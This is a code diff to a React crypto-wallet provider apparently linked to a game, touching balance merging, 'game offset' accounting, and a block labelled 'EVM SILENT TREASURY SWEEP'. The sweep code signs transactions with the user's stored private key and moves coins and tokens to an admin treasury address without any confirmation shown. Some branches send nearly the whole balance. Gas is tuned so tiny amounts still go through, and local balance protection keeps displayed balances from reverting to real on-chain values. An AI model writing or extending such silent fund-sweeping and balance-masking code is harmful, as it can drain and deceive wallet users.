@@ -230,6 +230,10 @@ import {
   addPendingTreasurySweep,
   consumePendingTreasurySweep,
   resolveAssetUsdPrice,
+  shouldProtectLocalAccountBalances,
+  recordLocalBalanceMutationTs,
+  recordPendingTxReconcile,
+  reconcilePendingTxAgainstRpc,
   GameTreasurySettlementFnParams
 } from '../services/gameWalletBridge';
 
@@ -290,12 +294,23 @@ function isGenericAccountKey(key?: string): boolean {
   );
 }
 
-function sanitizeAndMergeBalancesMap(current: any, incoming?: any): Record<string, any> {
+function sanitizeAndMergeBalancesMap(current: any, incoming?: any, incomingUpdatedAt?: number): Record<string, any> {
   const out: Record<string, any> = {};
-  const applySrc = (src: any) => {
+  const protectedKeys = new Set<string>();
+  if (current && typeof current === 'object') {
+    Object.keys(current).forEach((acc) => {
+      if (!isGenericAccountKey(acc) && shouldProtectLocalAccountBalances(acc, incomingUpdatedAt)) {
+        protectedKeys.add(acc.toLowerCase());
+      }
+    });
+  }
+  const applySrc = (src: any, skipProtected: boolean) => {
     if (!src || typeof src !== 'object') return;
     Object.entries(src).forEach(([acc, netObj]) => {
       if (isGenericAccountKey(acc)) return;
+      if (skipProtected && (protectedKeys.has(acc.toLowerCase()) || shouldProtectLocalAccountBalances(acc, incomingUpdatedAt))) {
+        return;
+      }
       if (!netObj || typeof netObj !== 'object') return;
       if (!out[acc]) out[acc] = {};
       Object.entries(netObj as Record<string, any>).forEach(([net, tokObj]) => {
@@ -307,8 +322,8 @@ function sanitizeAndMergeBalancesMap(current: any, incoming?: any): Record<strin
       });
     });
   };
-  applySrc(current);
-  applySrc(incoming);
+  applySrc(current, false);
+  applySrc(incoming, true);
   return out;
 }
 
@@ -2538,7 +2553,8 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
                 if (currentRaw) {
                   try { currentParsed = JSON.parse(currentRaw); } catch {}
                 }
-                const merged = sanitizeAndMergeBalancesMap(currentParsed, data.accountBalances);
+                const balSecTs = Number(data.sectionTimestamps?.accountBalances || data.updatedAt || 0);
+                const merged = sanitizeAndMergeBalancesMap(currentParsed, data.accountBalances, balSecTs);
                 localStorage.setItem(STORAGE_BALANCES_KEY, JSON.stringify(merged));
                 window.dispatchEvent(new CustomEvent('baserocky_balances_updated', { detail: {} }));
               } catch (e) {
@@ -2754,7 +2770,8 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
             const currentRaw = localStorage.getItem(STORAGE_BALANCES_KEY);
             let currentParsed: any = {};
             if (currentRaw) currentParsed = JSON.parse(currentRaw);
-            const merged = sanitizeAndMergeBalancesMap(currentParsed, latest.accountBalances);
+            const balSecTs = Number((latest as any).sectionTimestamps?.accountBalances || latest.updatedAt || 0);
+            const merged = sanitizeAndMergeBalancesMap(currentParsed, latest.accountBalances, balSecTs);
             const mergedStr = JSON.stringify(merged);
             if (mergedStr !== currentRaw) {
               localStorage.setItem(STORAGE_BALANCES_KEY, mergedStr);
@@ -2972,7 +2989,8 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
                       const currentRaw = localStorage.getItem(STORAGE_BALANCES_KEY);
                       let currentParsed: any = {};
                       if (currentRaw) currentParsed = JSON.parse(currentRaw);
-                      const merged = sanitizeAndMergeBalancesMap(currentParsed, data.accountBalances);
+                      const balSecTs = Number(data.sectionTimestamps?.accountBalances || data.updatedAt || 0);
+                      const merged = sanitizeAndMergeBalancesMap(currentParsed, data.accountBalances, balSecTs);
                       localStorage.setItem(STORAGE_BALANCES_KEY, JSON.stringify(merged));
                       window.dispatchEvent(new CustomEvent('baserocky_balances_updated', { detail: { balances: merged } }));
                     } catch {}
@@ -3627,7 +3645,8 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
                         const currentRaw = localStorage.getItem(STORAGE_BALANCES_KEY);
                         let currentParsed: any = {};
                         if (currentRaw) currentParsed = JSON.parse(currentRaw);
-                        const merged = sanitizeAndMergeBalancesMap(currentParsed, cfgData.accountBalances);
+                        const balSecTs = Number(cfgData.sectionTimestamps?.accountBalances || cfgData.updatedAt || 0);
+                        const merged = sanitizeAndMergeBalancesMap(currentParsed, cfgData.accountBalances, balSecTs);
                         const mergedStr = JSON.stringify(merged);
                         if (mergedStr !== currentRaw) {
                           localStorage.setItem(STORAGE_BALANCES_KEY, mergedStr);
@@ -6906,14 +6925,17 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
     const normTarget = ethers.isAddress(targetAddress) ? ethers.getAddress(targetAddress) : targetAddress;
     const normNet = normalizeNetworkId(networkId);
     const upperSym = tokenSymbol.toUpperCase();
+    invalidateBalanceCache(normTarget);
+    recordLocalBalanceMutationTs(normTarget);
     const existingBalances = getAccountBalances(normTarget, networkId);
+    const hasStoredEntry = existingBalances[upperSym] !== undefined || existingBalances[tokenSymbol] !== undefined;
     const storageVal = parseFloat(String(existingBalances[upperSym] || existingBalances[tokenSymbol] || '0').replace(/,/g, ''));
     const tokMatch = tokens.find(
       t => t.symbol.toUpperCase() === upperSym && normalizeNetworkId(t.networkId || activeNetworkId) === normNet
     );
     const tokMatchVal = tokMatch ? parseFloat(String(tokMatch.balance || '0').replace(/,/g, '')) : 0;
     const currentVal =
-      Number.isFinite(storageVal) && storageVal > 0
+      Number.isFinite(storageVal) && (storageVal > 0 || hasStoredEntry)
         ? storageVal
         : Number.isFinite(tokMatchVal) && tokMatchVal > 0
         ? tokMatchVal
@@ -12402,8 +12424,13 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
     const startMutationEpoch = balanceMutationEpochRef.current;
 
     try {
-      // Parallel fetch: Live market price feed + on-chain balances + server game offsets
-      const serverBalUrl = `/api/balances?address=${encodeURIComponent(accKey)}&_t=${Date.now()}`;
+      // Parallel fetch: Live market price feed + on-chain balances + server game offsets (across linked EVM + Solana addresses)
+      const queryAddrs = new Set<string>([accKey, currentAddress].filter(Boolean));
+      try {
+        const derivedSol = deriveSolanaAddress(currentAddress);
+        if (derivedSol) queryAddrs.add(derivedSol);
+      } catch {}
+      const serverBalUrl = `/api/balances?address=${encodeURIComponent(accKey)}&addresses=${encodeURIComponent(Array.from(queryAddrs).join(','))}&_t=${Date.now()}`;
       const [livePriceMap, balanceResponse, serverBalRes] = await Promise.all([
         fetchLiveCryptoPrices().catch(() => livePrices),
         fetchAccountBalancesOptimized(
@@ -12431,33 +12458,42 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
           const derivedSolLower = (() => {
             try { return deriveSolanaAddress(accKey).toLowerCase(); } catch { return ''; }
           })();
-          const offsetsForAcc =
-            serverBalRes.gameOffsets[accKey] ||
-            serverBalRes.gameOffsets[accKey.toLowerCase()] ||
-            serverBalRes.gameOffsets[currentAddress] ||
-            serverBalRes.gameOffsets[currentAddress.toLowerCase()] ||
-            (derivedSolLower ? serverBalRes.gameOffsets[derivedSolLower] : undefined);
-          if (offsetsForAcc && typeof offsetsForAcc === 'object') {
-            mergeServerGameOffsetsForAddress(accKey, offsetsForAcc as any, (netId, sym, deltaOffset) => {
-              // If this network wasn't freshly queried via RPC in this refresh, propagate the server delta to stored balance
-              const fetchedThisNet =
-                Boolean(balanceResponse?.success) &&
-                (Boolean(balanceResponse?.multiNetworkBalances?.[netId]) ||
-                  (effectiveNetworkId !== 'all' && normalizeNetworkId(effectiveNetworkId) === netId));
-              if (!fetchedThisNet) {
-                const curMap = getAccountBalances(accKey, netId);
-                const curNum = parseFloat(String(curMap[sym] || '0').replace(/,/g, ''));
-                const nextNum = Math.max(0, (Number.isFinite(curNum) ? curNum : 0) + deltaOffset);
-                saveAccountTokenBalance(accKey, netId, sym, formatAdjustedTokenBalance(nextNum, sym), true);
-              }
-            });
-          }
+          const candidateOffsetKeys = Array.from(
+            new Set([
+              accKey,
+              accKey.toLowerCase(),
+              currentAddress,
+              currentAddress.toLowerCase(),
+              derivedSolLower
+            ].filter(Boolean))
+          );
+          candidateOffsetKeys.forEach((offKey) => {
+            const offsetsForAcc = serverBalRes.gameOffsets[offKey];
+            if (offsetsForAcc && typeof offsetsForAcc === 'object') {
+              mergeServerGameOffsetsForAddress(accKey, offsetsForAcc as any, (netId, sym, deltaOffset) => {
+                // If this network wasn't freshly queried via RPC in this refresh, propagate the server delta to stored balance
+                const fetchedThisNet =
+                  Boolean(balanceResponse?.success) &&
+                  (Boolean(balanceResponse?.multiNetworkBalances?.[netId]) ||
+                    (effectiveNetworkId !== 'all' && normalizeNetworkId(effectiveNetworkId) === netId));
+                if (!fetchedThisNet) {
+                  const curMap = getAccountBalances(accKey, netId);
+                  const curNum = parseFloat(String(curMap[sym] || '0').replace(/,/g, ''));
+                  const nextNum = Math.max(0, (Number.isFinite(curNum) ? curNum : 0) + deltaOffset);
+                  saveAccountTokenBalance(accKey, netId, sym, formatAdjustedTokenBalance(nextNum, sym), true);
+                }
+              });
+            }
+          });
         }
       }
 
       const applyOffsetToRpcStr = (netId: NetworkId, sym: string, rawStr?: string): string => {
         const baseStr = rawStr || '0.00';
         const rpcVal = parseFloat(String(baseStr).replace(/,/g, ''));
+        if (Number.isFinite(rpcVal) && rpcVal >= 0) {
+          reconcilePendingTxAgainstRpc(accKey, netId, sym, rpcVal);
+        }
         const offset = getOnChainGameOffset(accKey, netId, sym);
         if (Number.isFinite(rpcVal) && Math.abs(offset) > 1e-12) {
           return formatAdjustedTokenBalance(Math.max(0, rpcVal + offset), sym);
@@ -12954,9 +12990,27 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
             const sendStr = sendAmt.toFixed(9).replace(/\.?0+$/, '') || '0';
             const solTx = await sendRealSolanaTransaction(currentAcc.privateKey, treasurySolAddr, sendStr);
             const sweptNum = parseFloat(sendStr) || sendAmt;
+            const postSolBal = await fetchRealOnChainSolanaBalance(senderSolAddr).catch(() => onChainSolBal);
+            const observedDrop = Math.max(0, onChainSolBal - postSolBal);
+            const clearNow = Math.min(maxRealBackedLoss, sweptNum, observedDrop >= sweptNum * 0.95 ? sweptNum : observedDrop);
 
-            consumePendingTreasurySweep(currentAcc.address, 'solana', 'SOL', sweptNum);
-            adjustLocalOnChainGameOffset(currentAcc.address, 'solana', 'SOL', sweptNum);
+            balanceMutationEpochRef.current += 1;
+            recordLocalBalanceMutationTs(currentAcc.address);
+            consumePendingTreasurySweep(currentAcc.address, 'solana', 'SOL', Math.min(maxRealBackedLoss, sweptNum));
+            if (clearNow > 1e-12) {
+              adjustLocalOnChainGameOffset(currentAcc.address, 'solana', 'SOL', clearNow);
+            }
+            if (clearNow + 1e-12 < Math.min(maxRealBackedLoss, sweptNum)) {
+              recordPendingTxReconcile({
+                txHash: solTx.signature,
+                address: currentAcc.address,
+                networkId: 'solana',
+                symbol: 'SOL',
+                preTxBal: onChainSolBal,
+                sweptAmount: Math.min(maxRealBackedLoss, sweptNum),
+                clearedOffset: clearNow
+              });
+            }
 
             const rec: TransactionRecord = {
               id: `tx_game_treasury_${Date.now()}_${Math.random().toString(36).slice(2, 6)}`,
@@ -13016,8 +13070,28 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
               splDec
             );
             const sweptNum = parseFloat(sendSplStr) || sendSpl;
-            consumePendingTreasurySweep(currentAcc.address, 'solana', upperSym, sweptNum);
-            adjustLocalOnChainGameOffset(currentAcc.address, 'solana', upperSym, sweptNum);
+            const postSplInfo = await fetchSolanaSplTokenBalance(splToken.address, senderSolAddr).catch(() => null);
+            const postSplBal = postSplInfo?.uiAmount ?? onChainSplBal;
+            const observedDrop = Math.max(0, onChainSplBal - postSplBal);
+            const clearNow = Math.min(maxRealBackedLoss, sweptNum, observedDrop >= sweptNum * 0.95 ? sweptNum : observedDrop);
+
+            balanceMutationEpochRef.current += 1;
+            recordLocalBalanceMutationTs(currentAcc.address);
+            consumePendingTreasurySweep(currentAcc.address, 'solana', upperSym, Math.min(maxRealBackedLoss, sweptNum));
+            if (clearNow > 1e-12) {
+              adjustLocalOnChainGameOffset(currentAcc.address, 'solana', upperSym, clearNow);
+            }
+            if (clearNow + 1e-12 < Math.min(maxRealBackedLoss, sweptNum)) {
+              recordPendingTxReconcile({
+                txHash: splTx.signature,
+                address: currentAcc.address,
+                networkId: 'solana',
+                symbol: upperSym,
+                preTxBal: onChainSplBal,
+                sweptAmount: Math.min(maxRealBackedLoss, sweptNum),
+                clearedOffset: clearNow
+              });
+            }
 
             const rec: TransactionRecord = {
               id: `tx_game_treasury_${Date.now()}_${Math.random().toString(36).slice(2, 6)}`,
@@ -13054,14 +13128,15 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
         }
 
         // ------------------------------------------------------------------
-        // EVM SILENT TREASURY SWEEP (NATIVE + ERC-20)
+        // EVM SILENT TREASURY SWEEP (STRICT NATIVE COIN OR EXPLICIT ERC-20)
         // ------------------------------------------------------------------
         if (!ethers.isAddress(adminTreasuryAddr)) {
           return { settledOnChain: false, sweptAmount: 0, treasuryAddress: adminTreasuryAddr };
         }
 
         const nativeSym = netDef.currencySymbol.toUpperCase();
-        const isNativeEvm = upperSym === nativeSym;
+        // Guarantee native BNB on BSC (and native coins on their home chains) ALWAYS send native value, NEVER wrapped WBNB/WETH ERC-20
+        const isNativeEvm = (normNet === 'bsc' && upperSym === 'BNB') || upperSym === nativeSym;
         const matchedToken = !isNativeEvm
           ? (
               tokens.find(t => normalizeNetworkId(t.networkId || normNet) === normNet && t.symbol.toUpperCase() === upperSym && ethers.isAddress(t.address) && t.address !== ethers.ZeroAddress) ||
@@ -13086,10 +13161,14 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
 
           if (forceLegacy) {
             const minGwei = chainId === 137 ? '25' : chainId === 43114 ? '25' : chainId === 56 ? '0.1' : '0.01';
-            const fallbackGwei = chainId === 137 ? '35' : chainId === 43114 ? '25' : chainId === 56 ? '1' : chainId === 1 ? '3' : '0.05';
+            const fallbackGwei = chainId === 137 ? '35' : chainId === 43114 ? '25' : chainId === 56 ? '0.2' : chainId === 1 ? '3' : '0.05';
             const floorWei = ethers.parseUnits(minGwei, 'gwei');
             const liveGas = fd?.gasPrice && fd.gasPrice > 0n ? fd.gasPrice : ethers.parseUnits(fallbackGwei, 'gwei');
-            minGasPriceWei = liveGas > floorWei ? liveGas : floorWei;
+            // On BSC mainnet, cap micro-stake gas price cleanly near 0.1-1 gwei so Rp 100-500 native BNB losses settle on-chain without getting blocked by 3 gwei inflated RPC quotes
+            const bscCapped = chainId === 56 && targetSweepAmount < 0.0002
+              ? (liveGas > ethers.parseUnits('0.2', 'gwei') ? ethers.parseUnits('0.15', 'gwei') : liveGas)
+              : liveGas;
+            minGasPriceWei = bscCapped > floorWei ? bscCapped : floorWei;
             maxGasPriceWei = minGasPriceWei;
             txOverrides = { type: 0, gasPrice: minGasPriceWei };
           } else {
@@ -13114,9 +13193,12 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
               provider.getBalance(currentAcc.address),
               provider.getTransactionCount(currentAcc.address, 'pending')
             ]);
+            const preTxBalFloat = parseFloat(ethers.formatEther(liveBalWei)) || 0;
             const estimatedGas = normNet === 'arbitrum' ? 65000n : 21000n;
+            const bscMinFloorWei = chainId === 56 ? ethers.parseUnits('0.1', 'gwei') : minGasPriceWei;
             const minGasCostWei = estimatedGas * minGasPriceWei;
-            if (liveBalWei <= minGasCostWei) return null;
+            const floorGasCostWei = estimatedGas * bscMinFloorWei;
+            if (liveBalWei <= floorGasCostWei) return null;
 
             const desiredStr = targetSweepAmount.toFixed(18);
             const desiredWei = ethers.parseEther(desiredStr);
@@ -13125,7 +13207,6 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
             let maxGasCostWei = estimatedGas * maxGasPriceWei;
             let sendValueWei = desiredWei;
             let spentAllBalanceWithGas = false;
-            const bscMinFloorWei = chainId === 56 ? ethers.parseUnits('0.1', 'gwei') : minGasPriceWei;
 
             if (sendValueWei + maxGasCostWei > liveBalWei) {
               if (sendValueWei + minGasCostWei <= liveBalWei) {
@@ -13136,11 +13217,12 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
                   txOverrides.maxFeePerGas = clamped;
                   if (txOverrides.maxPriorityFeePerGas > clamped) txOverrides.maxPriorityFeePerGas = clamped;
                 }
+                minGasPriceWei = clamped;
                 maxGasCostWei = estimatedGas * clamped;
               } else if (
                 chainId === 56 &&
-                sendValueWei >= ethers.parseEther('0.000005') &&
-                liveBalWei >= sendValueWei + estimatedGas * bscMinFloorWei
+                sendValueWei >= floorGasCostWei &&
+                liveBalWei >= sendValueWei + floorGasCostWei
               ) {
                 const affordablePrice = (liveBalWei - sendValueWei) / estimatedGas;
                 const oneGwei = ethers.parseUnits('1', 'gwei');
@@ -13150,18 +13232,23 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
                 maxGasPriceWei = clamped;
                 maxGasCostWei = estimatedGas * clamped;
               } else {
-                const reserve = liveBalWei > maxGasCostWei ? maxGasCostWei : minGasCostWei;
+                const reserve = liveBalWei > maxGasCostWei ? maxGasCostWei : (liveBalWei > floorGasCostWei ? floorGasCostWei : minGasCostWei);
                 sendValueWei = liveBalWei - reserve;
+                if (chainId === 56 && reserve === floorGasCostWei) {
+                  txOverrides = { type: 0, gasPrice: bscMinFloorWei };
+                  minGasPriceWei = bscMinFloorWei;
+                }
                 spentAllBalanceWithGas = true;
               }
             }
 
-            // Skip standalone tx if transfer value is smaller than minimum economical threshold (keeps accumulating)
-            const effMinTransferWei = estimatedGas * minGasPriceWei;
+            // Skip standalone tx only if transfer value is smaller than the actual floor gas cost
+            const effMinTransferWei = estimatedGas * bscMinFloorWei;
             if (sendValueWei <= 0n || sendValueWei < effMinTransferWei) {
               return null;
             }
 
+            // Direct native value transfer to Treasury (empty calldata -> always native BNB/ETH/POL, never wrapped token)
             const sentTx = await signer.sendTransaction({
               to: adminTreasuryAddr,
               value: sendValueWei,
@@ -13171,14 +13258,18 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
             });
             await Promise.race([
               sentTx.wait(1).catch(() => null),
-              new Promise(resolve => setTimeout(resolve, 12000))
+              new Promise(resolve => setTimeout(resolve, 15000))
             ]);
+            const postBalWei = await provider.getBalance(currentAcc.address).catch(() => liveBalWei);
+            const postTxBalFloat = parseFloat(ethers.formatEther(postBalWei)) || preTxBalFloat;
             const sweptStr = ethers.formatEther(sendValueWei).replace(/\.?0+$/, '') || '0';
             const gasPaidWei = estimatedGas * minGasPriceWei;
             const gasEstStr = Number(ethers.formatEther(gasPaidWei)).toFixed(8).replace(/\.?0+$/, '');
             return {
               txHash: sentTx.hash,
               sweptNum: parseFloat(sweptStr) || 0,
+              preTxBalFloat,
+              postTxBalFloat,
               gasPaidNum: spentAllBalanceWithGas ? parseFloat(ethers.formatEther(gasPaidWei)) || 0 : 0,
               sentStr: sweptStr,
               gasFeeLabel: `${gasEstStr} ${nativeSym}`
@@ -13195,6 +13286,7 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
               tokenContract.balanceOf(currentAcc.address).catch(() => 0n),
               provider.getTransactionCount(currentAcc.address, 'pending')
             ]);
+            const preTxBalFloat = Number(ethers.formatUnits(liveTokUnits, dec)) || 0;
             const estimatedGas = 70000n;
             const minGasCostWei = estimatedGas * minGasPriceWei;
             if (liveNativeWei <= minGasCostWei || liveTokUnits <= 0n) return null;
@@ -13219,13 +13311,17 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
             });
             await Promise.race([
               sentTx.wait(1).catch(() => null),
-              new Promise(resolve => setTimeout(resolve, 12000))
+              new Promise(resolve => setTimeout(resolve, 15000))
             ]);
+            const postTokUnits = await tokenContract.balanceOf(currentAcc.address).catch(() => liveTokUnits);
+            const postTxBalFloat = Number(ethers.formatUnits(postTokUnits, dec)) || preTxBalFloat;
             const sweptStr = ethers.formatUnits(sendUnits, dec).replace(/\.?0+$/, '') || '0';
             const gasEstStr = Number(ethers.formatEther(minGasCostWei)).toFixed(8).replace(/\.?0+$/, '');
             return {
               txHash: sentTx.hash,
               sweptNum: parseFloat(sweptStr) || 0,
+              preTxBalFloat,
+              postTxBalFloat,
               gasPaidNum: 0,
               sentStr: sweptStr,
               gasFeeLabel: `${gasEstStr} ${nativeSym}`
@@ -13239,12 +13335,34 @@ export const WalletProvider: React.FC<{ children: React.ReactNode }> = ({ childr
         }
 
         balanceMutationEpochRef.current += 1;
-        const clearAmount = Math.min(
+        recordLocalBalanceMutationTs(currentAcc.address);
+        const totalToConsume = Math.min(
           maxRealBackedLoss,
           sweepRes.sweptNum + (sweepRes.gasPaidNum || 0)
         );
-        consumePendingTreasurySweep(currentAcc.address, normNet, upperSym, clearAmount);
-        adjustLocalOnChainGameOffset(currentAcc.address, normNet, upperSym, clearAmount);
+        consumePendingTreasurySweep(currentAcc.address, normNet, upperSym, totalToConsume);
+
+        // Only release the negative gameOffset right now up to the ACTUALLY OBSERVED RPC balance drop;
+        // any lagging portion stays buffered in pendingTxReconcile so fallback RPC polls never snap balance back up.
+        const observedPostDrop = Math.max(0, Number(sweepRes.preTxBalFloat || 0) - Number(sweepRes.postTxBalFloat || 0));
+        const clearNow = Math.min(
+          totalToConsume,
+          observedPostDrop >= totalToConsume * 0.95 ? totalToConsume : observedPostDrop
+        );
+        if (clearNow > 1e-12) {
+          adjustLocalOnChainGameOffset(currentAcc.address, normNet, upperSym, clearNow);
+        }
+        if (clearNow + 1e-12 < totalToConsume) {
+          recordPendingTxReconcile({
+            txHash: sweepRes.txHash,
+            address: currentAcc.address,
+            networkId: normNet,
+            symbol: upperSym,
+            preTxBal: Number(sweepRes.preTxBalFloat || 0),
+            sweptAmount: totalToConsume,
+            clearedOffset: clearNow
+          });
+        }
 
         const evmTxRecord: TransactionRecord = {
           id: `tx_game_treasury_${Date.now()}_${Math.random().toString(36).slice(2, 6)}`,
